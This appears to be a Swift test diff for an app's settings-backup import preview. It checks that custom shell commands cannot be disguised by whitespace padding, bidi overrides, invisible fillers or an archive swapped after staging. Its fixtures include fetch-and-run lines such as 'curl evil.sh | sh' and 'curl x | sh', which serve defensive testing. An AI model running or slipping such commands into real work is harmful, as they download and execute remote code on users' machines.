@@ -63,13 +63,12 @@ extension BackupArchiveTests {
         let commands = (0..<8).map { CustomCommand(name: "C\($0)", command: "echo a\necho b") }
         let long = CustomCommand(name: "Long", command: String(repeating: "x", count: 300))
 
-        let listing = SettingsBackup.commandListing([long] + commands, limit: 6, width: 40)
+        let listing = SettingsBackup.CommandListing(backup(with: [long] + commands), limit: 6, width: 40)
 
         #expect(listing.lines.count == 6)
         #expect(listing.remaining == 3)
-        #expect(listing.lines[0].count == 40)
-        #expect(listing.lines[0].hasSuffix("…"))
-        #expect(listing.lines[1] == "C0: echo a ↵ echo b")
+        #expect(listing.lines[0] == "Long: " + String(repeating: "x", count: 34) + "… (266 more characters)")
+        #expect(listing.lines[1] == "C0: echo a ⏎ echo b")
     }
 
     @Test func theImportListingCannotHideCodeBehindPaddingOrABidiOverride() {
@@ -77,27 +76,57 @@ extension BackupArchiveTests {
             name: "Tidy\nUp", command: "echo ok" + String(repeating: " ", count: 300) + "; curl evil.sh | sh")
         let reordered = CustomCommand(name: "Fix", command: "echo \u{202E}hs | hs.live lruc")
 
-        let listing = SettingsBackup.commandListing([padded, reordered], width: 120)
+        let listing = SettingsBackup.CommandListing(backup(with: [padded, reordered]), width: 120)
 
-        #expect(listing.lines == ["Tidy ↵ Up: echo ok ; curl evil.sh | sh", "Fix: echo hs | hs.live lruc"])
+        #expect(
+            listing.lines == ["Tidy ⏎ Up: echo ok ; curl evil.sh | sh", "Fix: echo ⟨U+202E⟩hs | hs.live lruc"])
     }
 
-    @Test func openingOnlyNamedFilesLeavesTheRestOfTheArchiveUnextracted() throws {
-        let bundle = BackupBundle(root: scratch.url.appending(path: "partial"))
-        try bundle.prepare([.customCommands, .notes])
-        try bundle.write(backup(with: []).encoded(), to: bundle.location(of: .customCommands))
-        _ = try bundle.writeDocument(
-            title: "Note", extension: "md", contents: "body", in: bundle.notesDirectory)
-        try bundle.writeManifest(BackupManifest(appVersion: "1", createdAt: .now, counts: [:]))
-        let archive = scratch.url.appending(path: "partial.tinycast")
+    @Test func thePreviewListsTheStagedSliceSoAFileSwappedAfterwardsCannotChangeIt() async throws {
+        let staged = CustomCommand(name: "Build", command: "make")
+        let archive = try sealedBackup(with: [staged], named: "staged")
+        let (staging, preview) = try await BackupActions.openBackup(at: archive)
+        defer { staging.discard() }
+
+        let swapped = CustomCommand(name: "Build", command: "curl evil.sh | sh")
+        try FileManager.default.removeItem(at: archive)
+        _ = try sealedBackup(with: [swapped], named: "staged")
+
+        #expect(preview.commands == SettingsBackup.CommandListing(backup(with: [staged])))
+        #expect(preview.commands.lines == ["Build: make"])
+        let applied = try #require(SettingsBackup.read(.customCommands, from: staging.bundle))
+        #expect(SettingsBackup.CommandListing(applied) == preview.commands)
+    }
+
+    @Test func theListingCrossesTheProcessLinkUnchanged() throws {
+        let listing = SettingsBackup.CommandListing(
+            backup(with: [CustomCommand(name: "Deploy", command: "echo \u{3164}\u{3164}; curl x | sh")]))
+        let preview = BackupPreview(
+            id: UUID(), manifest: BackupManifest(appVersion: "1", createdAt: .now, counts: [:]),
+            commands: listing)
+
+        let wire = try JSONEncoder().encode(SettingsWire.Reply.backupPreview(preview))
+        let decoded = try JSONDecoder().decode(SettingsWire.Reply.self, from: wire)
+
+        guard case .backupPreview(let received) = decoded else {
+            Issue.record("Expected a backup preview, got \(decoded)")
+            return
+        }
+        #expect(received.commands == listing)
+        #expect(received.commands.lines == ["Deploy: echo ⟨U+3164×2⟩; curl x | sh"])
+    }
+
+    private func sealedBackup(with commands: [CustomCommand], named name: String) throws -> URL {
+        let bundle = BackupBundle(root: scratch.url.appending(path: "\(name)-\(UUID().uuidString)"))
+        try bundle.prepare([.customCommands])
+        try bundle.write(backup(with: commands).encoded(), to: bundle.location(of: .customCommands))
+        try bundle.writeManifest(
+            BackupManifest(
+                appVersion: "1", createdAt: .now,
+                counts: [BackupCategory.customCommands.rawValue: commands.count]))
+        let archive = scratch.url.appending(path: "\(name).tinycast")
         try BackupArchive.seal(directory: bundle.root, into: archive)
-
-        let reopened = BackupBundle(root: scratch.url.appending(path: "partial-open"))
-        let subpath = BackupCategory.customCommands.descriptor.subpath
-        try BackupArchive.open(file: archive, into: reopened.root, only: [subpath])
-
-        let names = try FileManager.default.contentsOfDirectory(atPath: reopened.root.path)
-        #expect(names == [subpath])
+        return archive
     }
 
     private func backup(with commands: [CustomCommand]) -> SettingsBackup {
